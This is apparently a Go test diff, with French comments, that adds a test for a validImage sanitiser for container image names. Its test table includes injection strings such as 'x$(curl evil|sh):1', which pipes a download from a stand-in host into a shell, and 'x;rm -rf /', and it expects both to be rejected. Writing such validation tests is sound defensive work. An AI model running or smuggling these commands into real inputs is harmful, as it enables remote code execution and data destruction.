@@ -119,3 +119,21 @@ func TestBuiltByCoolify(t *testing.T) {
 		t.Error("un service de compose construit par Coolify porte son uuid")
 	}
 }
+
+// Un nom d'image qui n'en est pas un (venu d'un secondaire) est retiré : il finirait dans une
+// commande proposée à copier.
+func TestValidImage(t *testing.T) {
+	for ref, want := range map[string]string{
+		"postiz-andy:andy": "postiz-andy:andy",
+		"ghcr.io/x/runner:2.3@sha256:" + strings.Repeat("a", 64): "ghcr.io/x/runner:2.3@sha256:" + strings.Repeat("a", 64),
+		"nginx":              "nginx",
+		"x$(curl evil|sh):1": "",
+		"x;rm -rf /":         "",
+		"a b:1":              "",
+		"":                   "",
+	} {
+		if got := validImage(ref); got != want {
+			t.Errorf("%q : %q, attendu %q", ref, got, want)
+		}
+	}
+}
